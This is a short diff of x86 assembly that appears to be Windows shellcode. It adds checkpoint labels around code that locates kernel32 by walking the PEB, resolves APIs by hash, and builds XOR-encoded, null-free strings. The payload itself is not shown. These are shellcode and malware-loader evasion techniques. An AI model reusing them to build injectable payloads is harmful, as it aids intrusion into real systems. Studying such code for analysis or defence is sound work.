@@ -140,12 +140,14 @@ main:
     mov  ecx, 0x01010301
     xor  ecx, 0x01010101
     sub  esp, ecx
+ckpt_stack_ready:
 
     ; Bootstrap: find kernel32 via PEB walk
     call find_module
     call get_export_directory
     call get_export_tables
     call save_export_context
+ckpt_peb_done:
 
 ; -- kernel32.dll (peb) --------------------------------------------
 
@@ -158,6 +160,8 @@ main:
     mov  eax, 0x73e2d87e
     call resolve_export_by_hash
     mov  [ebp-0x28], eax
+
+ckpt_api_ready:
 
 ; -- String Construction --
 
@@ -195,9 +199,13 @@ main:
     xor  eax, 0x01010101  ; decode -> 0x00007478
     mov  [edi+0x10], eax
 
+ckpt_strings_done:
+
 ; -- Structure Initialization --
 
 ; (no structures)
+
+ckpt_structs_done:
 
 ; -- Payload --
 
